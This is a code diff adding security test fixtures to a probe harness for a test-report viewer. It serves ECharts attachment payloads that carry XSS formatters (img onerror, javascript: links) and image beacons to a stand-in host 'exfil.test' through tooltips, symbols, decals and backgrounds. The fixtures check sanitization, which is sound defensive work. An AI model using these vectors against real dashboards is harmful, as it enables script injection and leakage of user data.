@@ -108,7 +108,181 @@
     },
   ];
 
-  window.__probeFixtures = { report, run, results, hostileWidget, hostileHtmlWidget };
+  // Uploaded ECharts attachment fixtures on run-probe / r-fail (openspec
+  // fix-attachment-echarts-sanitize, design §3 & §5 E1–E4):
+  //   - att-echarts-run6: declared vnd.echarts+json carrying run-6 EVALISH
+  //     (javascript: + img onerror) -> refused via OptionUnsafeError
+  //   - att-echarts-html: declared vnd.echarts+json carrying HTML-only
+  //     formatters (same-origin + cross-origin beacons, onerror, per-series
+  //     renderMode:'html') -> hardened to richText + confine on canvas
+  //   - att-echarts-shape-html / att-echarts-shape-evalish: bare
+  //     application/json upgraded via looksLikeEchartsOption
+  //   - att-echarts-imgurl / att-echarts-imgurl-empty / att-echarts-imgurl-bg:
+  //     canvas/richText image-URL vectors split by surface so both full
+  //     guard removal AND re-anchoring /image:\/\//i fire live beacons
+  const attPayloads = {
+    'att-echarts-run6': {
+      name: 'att-echarts-run6.echarts.json',
+      contentType: 'application/vnd.echarts+json',
+      body: JSON.stringify({
+        title: { text: 'Hostile Run-6 Attachment' },
+        tooltip: {
+          trigger: 'item',
+          formatter:
+            '<img src=x id="attRun6Img" onerror="window.__probeMark(\'att-run6-img-ran\')"><a href="javascript:window.__probeMark(\'att-run6-link-ran\')" id="attRun6Link">click</a>',
+        },
+        series: [
+          {
+            type: 'pie',
+            radius: ['0%', '80%'],
+            data: [
+              { name: 'alpha', value: 50 },
+              { name: 'beta', value: 50 },
+            ],
+          },
+        ],
+      }),
+    },
+    'att-echarts-html': {
+      name: 'att-echarts-html.echarts.json',
+      contentType: 'application/vnd.echarts+json',
+      body: JSON.stringify({
+        title: { text: 'Hostile HTML-Only Attachment' },
+        tooltip: {
+          trigger: 'item',
+          renderMode: 'html',
+          formatter:
+            '<img src="/__beacon?via=att-html-same" id="attHtmlSameBeacon"><img src="http://exfil.test/__beacon?via=att-html-cross" id="attHtmlCrossBeacon"><img src=x id="attHtmlImg" onerror="window.__probeMark(\'att-html-img-ran\')">',
+        },
+        series: [
+          {
+            type: 'pie',
+            radius: ['0%', '80%'],
+            tooltip: {
+              renderMode: 'html',
+              formatter:
+                '<img src="/__beacon?via=att-series-same" id="attSeriesSameBeacon"><img src="http://exfil.test/__beacon?via=att-series-cross" id="attSeriesCrossBeacon"><img src=x id="attSeriesImg" onerror="window.__probeMark(\'att-html-series-ran\')">',
+            },
+            data: [
+              { name: 'gamma', value: 60 },
+              { name: 'delta', value: 40 },
+            ],
+          },
+        ],
+      }),
+    },
+    'att-echarts-shape': {
+      name: 'att-echarts-shape.json',
+      contentType: 'application/json',
+      body: JSON.stringify({
+        xAxis: { type: 'category', data: ['s1', 's2'] },
+        yAxis: { type: 'value' },
+        tooltip: {
+          trigger: 'axis',
+          renderMode: 'html',
+          formatter:
+            '<img src="/__beacon?via=att-shape-same" id="attShapeBeacon"><img src=x id="attShapeImg" onerror="window.__probeMark(\'att-shape-img-ran\')">',
+        },
+        series: [{ type: 'bar', name: 'lat', data: [100, 100] }],
+      }),
+    },
+    'att-echarts-shape-evalish': {
+      name: 'att-echarts-shape-evalish.json',
+      contentType: 'application/json',
+      body: JSON.stringify({
+        xAxis: { type: 'category', data: ['s1', 's2'] },
+        yAxis: { type: 'value' },
+        tooltip: {
+          trigger: 'axis',
+          formatter:
+            '<img src=x id="attShapeEvalImg" onerror="window.__probeMark(\'att-shape-eval-ran\')"><a href="javascript:window.__probeMark(\'att-shape-eval-link\')">click</a>',
+        },
+        series: [{ type: 'bar', name: 'lat', data: [100, 100] }],
+      }),
+    },
+    'att-echarts-imgurl': {
+      name: 'att-echarts-imgurl.echarts.json',
+      contentType: 'application/vnd.echarts+json',
+      body: JSON.stringify({
+        xAxis: { type: 'category', data: ['a', 'b'] },
+        yAxis: { type: 'value' },
+        series: [
+          { type: 'line', symbol: 'image:///__beacon?via=imgurl-sym', symbolSize: 20, data: [10, 20] },
+          { type: 'line', symbol: 'image:////exfil.test/__beacon?via=imgurl-proto', symbolSize: 20, data: [15, 25] },
+        ],
+      }),
+    },
+    'att-echarts-imgurl-empty': {
+      name: 'att-echarts-imgurl-empty.echarts.json',
+      contentType: 'application/vnd.echarts+json',
+      body: JSON.stringify({
+        xAxis: { type: 'category', data: ['a', 'b'] },
+        yAxis: { type: 'value' },
+        series: [
+          { type: 'line', symbol: 'emptyimage:///__beacon?via=empty-sym', symbolSize: 20, data: [10, 20] },
+          {
+            type: 'bar',
+            itemStyle: { decal: { symbol: 'emptyImage://http://exfil.test/__beacon?via=empty-decal' } },
+            data: [15, 25],
+          },
+        ],
+      }),
+    },
+    'att-echarts-imgurl-bg': {
+      name: 'att-echarts-imgurl-bg.echarts.json',
+      contentType: 'application/vnd.echarts+json',
+      body: JSON.stringify({
+        backgroundColor: { image: '__beacon_rel', repeat: 'repeat' },
+        xAxis: {
+          type: 'category',
+          data: ['{tag|A}', 'B'],
+          axisLabel: {
+            rich: {
+              tag: { backgroundColor: { image: 'http://exfil.test/__beacon?via=rich-bg' } },
+            },
+          },
+        },
+        yAxis: { type: 'value' },
+        tooltip: {
+          trigger: 'item',
+          backgroundColor: { image: '/__beacon?via=tooltip-bg' },
+        },
+        series: [{ type: 'bar', data: [50, 80] }],
+      }),
+    },
+  };
+
+  const failResultDoc = {
+    id: 'r-fail',
+    name: 'bad case',
+    fullName: 'bad case',
+    status: 'failed',
+    start: PROBE_TS,
+    stop: PROBE_TS + 500,
+    duration: 500,
+    labels: [],
+    groupedLabels: {},
+    parameters: [],
+    links: [],
+    steps: [],
+    error: {},
+    history: [],
+    retries: [],
+    breadcrumbs: [],
+    attachments: Object.entries(attPayloads).map(([id, p]) => ({
+      used: false,
+      link: {
+        id,
+        name: p.name,
+        originalFileName: p.name,
+        ext: '.json',
+        contentType: p.contentType,
+        contentLength: p.body.length,
+      },
+    })),
+  };
+
+  window.__probeFixtures = { report, run, results, hostileWidget, hostileHtmlWidget, attPayloads, failResultDoc };
   // node-env shims (vite normally provides these via define/optimizer)
   window.process =
     window.process ||
@@ -181,9 +355,36 @@
         },
       });
     }
+    if (u.includes('/testruns/run-probe/results/') && u.includes('/report/data/attachments/')) {
+      const id = decodeURIComponent(u.split('/report/data/attachments/')[1].split('?')[0]);
+      const p = attPayloads[id];
+      if (p) {
+        return new Response(p.body, { status: 200, headers: { 'content-type': p.contentType } });
+      }
+      return new Response('not found', { status: 404 });
+    }
+    if (u.includes('/testruns/run-probe/results/r-fail/document')) return json(failResultDoc);
+    if (u.includes('/testruns/run-probe/results/r-pass/document')) {
+      return json({
+        ...failResultDoc,
+        id: 'r-pass',
+        name: 'ok case',
+        fullName: 'ok case',
+        status: 'passed',
+        attachments: [],
+      });
+    }
     if (u.includes('/testruns/run-probe/results/') && u.includes('/attachments')) return json({ data: [] });
     if (u.includes('/testruns/run-probe/report') && !u.includes('/results')) return json({ data: report });
-    if (u.includes('/testruns/run-probe/results')) return json({ data: results, page: { total: 2 } });
+    if (u.includes('/testruns/run-probe/results')) {
+      if (u.includes('id%3D%3Dr-fail') || u.includes('id==r-fail')) {
+        return json({ data: [results[1]], page: { total: 1 } });
+      }
+      if (u.includes('id%3D%3Dr-pass') || u.includes('id==r-pass')) {
+        return json({ data: [results[0]], page: { total: 1 } });
+      }
+      return json({ data: results, page: { total: 2 } });
+    }
     if (u.includes('/testruns/run-probe')) return json({ data: run });
     if (u.includes('/api/v1/projects') && u.endsWith('/projects'))
       return json({ data: [{ id: 'demo', name: 'demo', role: 'maintainer' }] });
